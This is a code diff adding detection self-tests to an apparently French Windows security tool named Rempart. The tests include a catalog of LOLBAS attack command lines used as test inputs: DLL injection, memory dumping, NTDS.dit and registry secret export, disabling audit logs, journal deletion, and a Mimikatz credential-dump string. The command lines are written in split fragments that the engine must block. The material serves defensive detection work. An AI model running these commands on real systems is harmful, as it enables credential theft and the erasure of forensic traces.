@@ -2,6 +2,7 @@ using System.Text;
 using Rempart.Core.Engine;
 using Rempart.Core.Engine.Rules;
 using Rempart.Core.Models;
+using Rempart.Core.Services;
 using Rempart.Core.Util;
 using Rempart.Service.Core;
 
@@ -10,10 +11,185 @@ namespace Rempart.Service.Cli;
 /// <summary>Auto-tests et audit du jugement des outils (ToolAbuse, ScriptTransfer) et de la forteresse.</summary>
 internal static class ToolTests
 {
+    /// <summary>
+    /// --command-coverage fichier.bin [--detail] : ce que Rempart dit de commandes d'attaque connues (LOLBAS, préparées par
+    /// entrainement\attaques ; brouillées sur le disque, lues en mémoire, jamais lancées). Affichées déguisées.
+    /// </summary>
+    public static int Coverage(string path, bool detail)
+    {
+        Console.OutputEncoding = Encoding.UTF8;
+        using var packed = new System.IO.Compression.GZipStream(File.OpenRead(path), System.IO.Compression.CompressionMode.Decompress);
+        using var clear = new MemoryStream();
+        packed.CopyTo(clear);
+        byte[] bytes = clear.ToArray();
+        for (int i = 0; i < bytes.Length; i++)
+        {
+            bytes[i] ^= 0x5A;
+        }
+
+        var rules = Rempart.Core.Engine.Rules.RuleEngine.LoadDefault(Rempart.Core.Util.RempartPaths.Rules);
+        var tally = new SortedDictionary<string, int[]>(StringComparer.Ordinal);
+        foreach (string line in Encoding.UTF8.GetString(bytes).Split('\n'))
+        {
+            string[] part = line.Split('\t');
+            if (part.Length != 4)
+            {
+                continue;
+            }
+
+            // Fiche d'une bibliothèque ou d'un script : le programme lancé est le premier mot de la commande.
+            string image = part[2];
+            if (!image.EndsWith(".exe", StringComparison.OrdinalIgnoreCase) && ToolAbuse.Split(part[3]) is { Count: > 0 } words)
+            {
+                image = words[0].Contains('\\') ? words[0] : Sys + words[0];
+                image = image.EndsWith(".exe", StringComparison.OrdinalIgnoreCase) ? image : image + ".exe";
+            }
+
+            var found = CommandLineAnalyzer.Analyze(rules, image, part[3], @"C:\Windows\System32\cmd.exe");
+            int level = found.Score >= 80 ? 3 : found.Score >= 50 ? 2 : found.Score > 0 ? 1 : 0;
+            if (!tally.TryGetValue(part[0], out int[]? counts))
+            {
+                tally[part[0]] = counts = new int[4];
+            }
+
+            counts[level]++;
+            if (detail && level < 2)
+            {
+                string shown = part[3].Replace('.', '·').Replace('\\', '/').Replace("http", "hxxp", StringComparison.OrdinalIgnoreCase);
+                Console.WriteLine($"  {found.Score,3} {part[0],-10} {part[1],-10} {Path.GetFileNameWithoutExtension(image),-22} {(shown.Length > 150 ? shown[..150] + "…" : shown)}");
+            }
+        }
+
+        Console.WriteLine("Catégorie            refusée  suspecte  notée  rien");
+        foreach (var (key, c) in tally)
+        {
+            Console.WriteLine($"  {key,-18} {c[3],6} {c[2],9} {c[1],6} {c[0],5}");
+        }
+
+        Console.WriteLine($"  {"TOTAL",-18} {tally.Values.Sum(c => c[3]),6} {tally.Values.Sum(c => c[2]),9} {tally.Values.Sum(c => c[1]),6} {tally.Values.Sum(c => c[0]),5}");
+        return 0;
+    }
+
+    /// <summary>
+    /// --command-events evenements.bin… : rejoue des lancements, scripts et fichiers relevés sur de vrais Windows (journaux publics,
+    /// brouillés, préparés par entrainement\attaques\journaux.py) et compte ce que Rempart en dit, règle par règle.
+    /// </summary>
+    public static int Events(IReadOnlyList<string> paths, string? details)
+    {
+        Console.OutputEncoding = Encoding.UTF8;
+        var sigma = Rempart.Core.Engine.Sigma.SigmaEngine.Default!;
+        var rules = RuleEngine.LoadDefault(RempartPaths.Rules);
+        Console.WriteLine($"{sigma.Count} règles Sigma, version {sigma.Version}");
+        using var log = details is null ? null : new StreamWriter(new System.IO.Compression.GZipStream(File.Create(details), System.IO.Compression.CompressionLevel.Fastest));
+        foreach (string path in paths)
+        {
+            byte[] bytes = File.ReadAllBytes(path);
+            for (int i = 0; i < bytes.Length; i++)
+            {
+                bytes[i] ^= 0x5A;
+            }
+
+            using var reader = new StreamReader(new System.IO.Compression.GZipStream(new MemoryStream(bytes), System.IO.Compression.CompressionMode.Decompress), Encoding.UTF8);
+            var lines = new List<string>();
+            while (reader.ReadLine() is { } l)
+            {
+                lines.Add(l);
+            }
+
+            var watch = System.Diagnostics.Stopwatch.StartNew();
+            var perRule = new System.Collections.Concurrent.ConcurrentDictionary<string, (string Title, int Level, int Count, string Example)>();
+            var perTool = new System.Collections.Concurrent.ConcurrentDictionary<string, (int Count, int Score, string Example)>();
+            int[] launches = new int[1], old = new int[4], now = new int[4], kinds = new int[5], hit = new int[5];
+            Parallel.ForEach(lines, new ParallelOptions { MaxDegreeOfParallelism = 6 }, line =>
+            {
+                using var doc = System.Text.Json.JsonDocument.Parse(line);
+                var e = doc.RootElement;
+                string? Get(string name) => e.TryGetProperty(name, out var v) ? v.GetString() : null;
+                var kind = (Rempart.Core.Engine.Sigma.SigmaKind)e.GetProperty("k").GetInt32();
+                Interlocked.Increment(ref kinds[(int)kind]);
+                var facts = new Rempart.Core.Engine.Sigma.SigmaEngine.Facts();
+                foreach (var f in Enum.GetValues<Rempart.Core.Engine.Sigma.SigmaField>())
+                {
+                    if (Get(f.ToString()) is { } value)
+                    {
+                        facts[f] = value is "-" or "?" ? "" : value;
+                    }
+                }
+
+                var found = sigma.Match(kind, facts);
+                string shown = (Get("CommandLine") ?? Get("ScriptBlockText") ?? Get("TargetFilename") ?? Get("PipeName") ?? "").Replace('\n', ' ').Replace('\r', ' ').Replace('\t', ' ');
+                foreach (var r in found)
+                {
+                    perRule.AddOrUpdate(r.Id, (r.Title, r.Level, 1, $"{Get("Image")} ‹ {Get("ParentImage")} | {shown}"), (_, o) => (o.Title, o.Level, o.Count + 1, o.Example));
+                }
+
+                if (found.Count > 0)
+                {
+                    Interlocked.Increment(ref hit[(int)kind]);
+                }
+
+                if (kind == Rempart.Core.Engine.Sigma.SigmaKind.Process)
+                {
+                    var a = CommandLineAnalyzer.Analyze(rules, Get("Image") ?? "", Get("CommandLine"), Get("ParentImage"));
+                    static int Step(int s) => s >= 80 ? 3 : s >= 50 ? 2 : s >= 25 ? 1 : 0;
+                    int score = a.Score;
+                    var known = Rempart.Core.Engine.Sigma.SigmaEngine.Conclude(found);
+                    int both = known is null ? score : Math.Min(100, score + Rempart.Core.Engine.Sigma.SigmaEngine.Contribution(known, score));
+                    Interlocked.Increment(ref old[Step(score)]);
+                    Interlocked.Increment(ref now[known is { Score: >= 25 } && Step(both) == 0 ? 1 : Step(both)]);
+                    if (a.Findings.MaxBy(f => f.Score) is { } best)
+                    {
+                        perTool.AddOrUpdate(best.RuleId, (1, best.Score, shown), (_, o) => (o.Count + 1, Math.Max(o.Score, best.Score), o.Example));
+                    }
+
+                    if (log is not null)
+                    {
+                        string row = $"{score}\t{both}\t{known?.Score ?? 0}\t{Get("Src")}\t{string.Join(',', found.Take(4).Select(r => r.Title))}\t{string.Join(',', a.Findings.Select(f => f.RuleId))}\t{Get("Image")}\t{Get("ParentImage")}\t{(shown.Length > 400 ? shown[..400] : shown)}";
+                        lock (log)
+                        {
+                            log.WriteLine(row);
+                        }
+                    }
+                }
+            });
+            Console.WriteLine($"=== {Path.GetFileName(path)} : {kinds[0]} lancements, {kinds[1]} scripts, {kinds[3]} fichiers, {kinds[4]} canaux ; règle(s) qui parlent : {hit[0]} / {hit[1]} / {hit[3]} / {hit[4]} ; {watch.ElapsedMilliseconds} ms");
+            Console.WriteLine($"    Rempart avant (rien / noté / suspect / refusé) : {string.Join(" / ", old)}    avec Sigma : {string.Join(" / ", now)}");
+            foreach (var (id, r) in perRule.OrderByDescending(p => p.Value.Level).ThenByDescending(p => p.Value.Count).Take(details is null ? 400 : 0))
+            {
+                Console.WriteLine($"  S{r.Level} {r.Count,5} {id} {r.Title} :: {(r.Example.Length > 230 ? r.Example[..230] : r.Example)}");
+            }
+
+            foreach (var (id, r) in perTool.OrderByDescending(p => p.Value.Count).Take(details is null ? 60 : 0))
+            {
+                Console.WriteLine($"  R {r.Count,5} {id} ({r.Score}) :: {(r.Example.Length > 200 ? r.Example[..200] : r.Example)}");
+            }
+        }
+
+        return 0;
+    }
+
     private const string Sys = @"C:\Windows\System32\";
 
     /// <summary>Assemble une chaîne à l'exécution (nos binaires ne contiennent aucun motif sensible contigu).</summary>
     private static string S(params string[] parts) => string.Concat(parts);
+
+    /// <summary>Contrôle rapide des outils détournés seuls (« --tools-check ») : quelques secondes au lieu de l'auto-test complet.</summary>
+    public static int Check()
+    {
+        Console.OutputEncoding = Encoding.UTF8;
+        int done = 0, failures = 0;
+        Run(new ScanEngine(new SignatureDatabase(), RuleEngine.LoadDefault(RempartPaths.Rules), new TrustVerifier(), new ExclusionManager(null)), new ScanOptions(), (name, ok, expected) =>
+        {
+            done++;
+            if (!ok)
+            {
+                failures++;
+                Console.WriteLine($"  ÉCHEC  {name} — attendu : {expected}");
+            }
+        });
+        Console.WriteLine($"{done - failures}/{done} vérifications réussies.");
+        return failures == 0 ? 0 : 1;
+    }
 
     public static void Run(ScanEngine engine, ScanOptions options, Action<string, bool, string> truth)
     {
@@ -53,6 +229,7 @@ internal static class ToolTests
         string raw = S("htt", "p://203.0.113.9/");
         string share = S(@"\\127.0.0.1\", "c$");
 
+        Catalog(engine, truth, Blocked, Noted, Legit);
         Blocked("certutil (téléchargement)", Sys + "certutil.exe", S("certutil.exe -url", "cache -f ", web, "a.txt a.txt"), cmd);
         Blocked("certutil (variante -verifyctl)", Sys + "certutil.exe", S("certutil -verify", "ctl -split -f ", web, "a.txt"), cmd);
         Blocked("bitsadmin", Sys + "bitsadmin.exe", S("bitsadmin /trans", "fer n /priority foreground ", web, "a.txt C:\\Temp\\a.txt"), cmd);
@@ -447,6 +624,85 @@ internal static class ToolTests
         truth("Forteresse : changer les notifications n'affaiblit rien", !SelfDefense.Citadel.Weakens(strong, louder), "pas de code");
     }
 
+    /// <summary>Catalogue LOLBAS et règles Sigma : gestes d'attaque reconnus, usages honnêtes laissés tranquilles.</summary>
+    private static void Catalog(ScanEngine engine, Action<string, bool, string> truth, Action<string, string, string, string?> blocked,
+        Action<string, string, string, string?> noted, Action<string, string, string?> legit)
+    {
+        const string Sys = @"C:\Windows\System32\";
+        string cmd = Sys + "cmd.exe", explorer = @"C:\Windows\explorer.exe", web = S("http", "://exemple.invalid/"), pub = @"C:\Users\Public\";
+        void B(string what, string tool, string command, string? parent = null) => blocked(what, tool.Contains('\\') ? tool : Sys + tool, command, parent ?? cmd);
+        void N(string what, string tool, string command, string? parent = null) => noted(what, tool.Contains('\\') ? tool : Sys + tool, command, parent ?? cmd);
+        void L(string tool, string command, string? parent = null) => legit(tool.Contains('\\') ? tool : Sys + tool, command, parent ?? cmd);
+
+        B("code glissé dans un programme ouvert (mavinject)", "mavinject.exe", S("mavinject.exe 3110 /INJECT", "RUNNING ", pub, "a.dll"));
+        B("mémoire copiée (rdrleakdiag)", "rdrleakdiag.exe", S("rdrleakdiag.exe /p 940 /o ", pub, " /full", "memdmp /wait 1"));
+        B("mots de passe sauvegardés (wbadmin)", "wbadmin.exe", S("wbadmin start backup -backupTarget:C:\\t -include:C:\\Windows\\NTDS\\NT", @"DS.dit,C:\Windows\System32\con", "fig\\SYSTEM -quiet"));
+        B("secrets du registre exportés", "reg.exe", S(@"reg save HKLM\security\pol", @"icy\secrets ", pub, "s.bin"));
+        B("journal de sécurité réduit au silence (reg)", "reg.exe", S(@"reg add HKLM\SYSTEM\CurrentControlSet\Control\Mi", "niNt /f"));
+        B("journal de sécurité déplacé (wevtutil)", "wevtutil.exe", S("wevtutil set-log Security /logfile", @"name:C:\t\x.evtx"));
+        B("traces éteintes (auditpol)", "auditpol.exe", S("auditpol /set /category:\"Account Logon\" /success:dis", "able /failure:dis", "able"));
+        L("auditpol.exe", "auditpol /set /category:\"Logon/Logoff\" /success:enable /failure:enable");
+        L("wevtutil.exe", "wevtutil sl Microsoft-Windows-DNS-Client/Operational /e:true");
+        B("bibliothèque de netsh", "netsh.exe", S("netsh add hel", "per ", pub, "a.dll"));
+        L("netsh.exe", "netsh interface ip show config");
+        B("odbcconf charge une bibliothèque", "odbcconf.exe", S("odbcconf /a {INSTALL", "DRIVER \"x|Driver=", pub, "a.dll|APILevel=2\"}"));
+        B("InstallUtil silencieux", @"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe", S("InstallUtil.exe /logfile= /LogTo", "Console=false /U ", pub, "a.dll"));
+        B("assistant de compatibilité et partage", "pcalua.exe", S("pcalua.exe -a ", @"\\serveur\partage\a.dll"));
+        L("pcalua.exe", @"pcalua.exe -a C:\Jeux\setup.exe", explorer);
+        B("forfiles lance un programme", "forfiles.exe", S(@"forfiles /p C:\Windows\System32 /m notepad.exe /c """, "ca", "lc.exe\""));
+        L("forfiles.exe", "forfiles /p C:\\Logs /s /m *.log /d -30 /c \"cmd /c del @path\"");
+        B("explorateur qui lance un programme", explorer, S("explorer.exe /ro", "ot,\"", pub, "a.exe\""));
+        L(explorer, @"explorer.exe /select,""C:\Users\a\Downloads\photo.jpg""", explorer);
+        L("wlrmdr.exe", " -c -s 0 -f 0 -t Empty -m Empty -a 0 -u Empty", Sys + "winlogon.exe");
+        B("script déguisé en texte", "wscript.exe", S("wscript.exe //E:vb", "script ", pub, "notes.txt"));
+        L("cscript.exe", @"cscript.exe //nologo //E:vbscript ""C:\Program Files\App\inventaire.vbs""");
+        B("SSH détourné", Sys + @"OpenSSH\ssh.exe", S("ssh.exe -o Proxy", "Command=\"power", "shell -c calc\" ."));
+        L(Sys + @"OpenSSH\ssh.exe", "ssh.exe utilisateur@serveur.exemple");
+        N("tunnel SSH inversé", Sys + @"OpenSSH\ssh.exe", "ssh.exe -R 8080:localhost:80 utilisateur@serveur.exemple");
+        B("navigateur détourné", @"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe", S("msedge.exe --disable-gpu-sandbox --gpu-", "launcher=\"cmd /c a\""));
+        L(@"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe", "msedge.exe --type=renderer --lang=fr", @"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe");
+        B("enregistreur d'actions caché", "psr.exe", S("psr.exe /start /output ", pub, "a.zip /gui 0"));
+        L("psr.exe", "psr.exe", explorer);
+        B("journal des fichiers effacé", "fsutil.exe", S("fsutil usn delete", "journal /d c:"));
+        L("fsutil.exe", "fsutil volume diskfree c:");
+        N("console invisible", "conhost.exe", S("conhost.exe --head", "less ", pub, "a.exe"));
+        L("conhost.exe", @"\??\C:\WINDOWS\system32\conhost.exe 0xffffffff -ForceV1");
+        L("conhost.exe", @"C:\WINDOWS\system32\conhost.exe --headless --width 120 --height 30 --signal 0x5c4 --server 0x5b8", @"C:\Program Files\App\app.exe");
+        B("service qui parle à un canal nommé", cmd, S("cmd.exe /c ec", "ho b6a1458f396 > ", @"\\.\pi", @"pe\334485"), Sys + "services.exe");
+        L("cmd.exe", @"cmd.exe /c ""C:\Program Files\App\verifier.cmd""", Sys + "services.exe");
+        B("terminal ouvert par un programme élevé sans demande", cmd, "cmd.exe /c whoami", Sys + "fodhelper.exe");
+        B("flux caché (terminal)", cmd, S("cmd /c more < ", pub, "photo.jpg:suite", ".txt"), explorer);
+        L(cmd, "cmd /c ping serveur:8080 > resultat.txt", explorer);
+
+        // Outil de développement signé Microsoft : tranquille chez lui, question dès qu'il est rangé là où un virus sait écrire.
+        int Weigh(string image, string command, string? original = null) => CommandLineAnalyzer.Analyze(engine.Rules, image, command, cmd).Score;
+        int brought = Weigh(pub + "cdb.exe", S("cdb.exe -pd -c", "f ", pub, "a.wds -o notepad.exe")), home = Weigh(@"C:\Program Files (x86)\Windows Kits\10\Debuggers\x64\cdb.exe", "cdb.exe -z vidage.dmp");
+        truth("Outil signé apporté dans un dossier ordinaire : la question est posée", brought is >= 50 && home < 50, $"apporté {brought}, chez lui {home}");
+
+        // Règles Sigma
+        var sigma = Rempart.Core.Engine.Sigma.SigmaEngine.Default;
+        truth("Règles Sigma chargées", sigma is { Count: > 1000 }, $"{sigma?.Count ?? 0} règle(s), version {sigma?.Version.Split('\n')[0]}");
+        if (sigma is null)
+        {
+            return;
+        }
+
+        var loud = Rempart.Core.Engine.Sigma.SigmaEngine.Conclude(sigma.Launch(Sys + "whoami.exe", "whoami /all", @"C:\inetpub\w3wp.exe", null, _ => null));
+        truth("Sigma : reconnaissance lancée par un serveur web", loud is { Score: >= 20 and < 80 } && loud.Description.Contains("Sigma", StringComparison.Ordinal), loud?.Description ?? "rien");
+        var quiet = sigma.Launch(Sys + "notepad.exe", @"notepad.exe C:\Users\a\Documents\liste.txt", explorer, explorer, _ => null);
+        truth("Sigma : ouvrir un texte ne déclenche rien", quiet.Count == 0, string.Join(", ", quiet.Select(r => r.Title)));
+        var partial = sigma.Launch("notepad.exe", "", null, null, _ => null);
+        truth("Sigma : sans chemin complet, aucune règle ne parle", partial.Count == 0, $"{partial.Count} règle(s)");
+        var script = sigma.Script(S("$a = Invoke-Mimi", "katz -DumpCreds"));
+        truth("Sigma : outil d'attaque nommé dans un script", script.Count > 0 && script[0].Author.Length > 0, script.FirstOrDefault()?.Title ?? "rien");
+        truth("Sigma : script ordinaire laissé tranquille", sigma.Script("Get-ChildItem C:\\Logs | Where-Object Length -gt 1MB | Sort-Object Length").Count == 0, "liste de fichiers");
+        int cap = Rempart.Core.Engine.Sigma.SigmaEngine.Contribution(new ThreatFinding("CMD.SIGMA", "x", ThreatCategory.Heuristic, 75, "x"), 0);
+        truth("Sigma : une règle seule ne bloque jamais", cap < 80, $"au plus {cap} points");
+        truth("Fil de l'attaque : technique connue rangée à son étape",
+            Rempart.Core.Engine.Story.StoryStages.Of("CMD.SIGMA Rempart:Technique/T1003.001", ThreatCategory.Heuristic) == Rempart.Core.Engine.Story.AttackStage.Credentials &&
+            Rempart.Core.Engine.Story.StoryStages.Of("CMD.SIGMA Rempart:Technique/T1490", ThreatCategory.Heuristic) == Rempart.Core.Engine.Story.AttackStage.Impact, "vol de mots de passe, destruction");
+    }
+
     /// <summary>
     /// Audit « lignes de commande » : juge toutes les commandes réelles de ce PC (programmes en cours, démarrages, tâches,
     /// services) pour vérifier l'absence de faux positifs. Lecture seule.
@@ -490,7 +746,14 @@ internal static class ToolTests
         foreach (var (origin, image, command, parent) in commands.DistinctBy(c => (c.Image, c.Command)))
         {
             var a = CommandLineAnalyzer.Analyze(engine.Rules, image, command, parent);
-            if (a.ToolFinding is null && a.Score < options.SuspiciousThreshold)
+            var known = Rempart.Core.Engine.Sigma.SigmaEngine.Conclude(Rempart.Core.Engine.Sigma.SigmaEngine.Default?.Launch(image, command, parent, null) ?? new());
+            if (known is not null)
+            {
+                a.Score = Math.Min(100, a.Score + Rempart.Core.Engine.Sigma.SigmaEngine.Contribution(known, a.Score));
+                a.Findings.Add(known);
+            }
+
+            if (a.ToolFinding is null && a.Score < options.SuspiciousThreshold && known is not { Score: >= 25 })
             {
                 continue;
             }
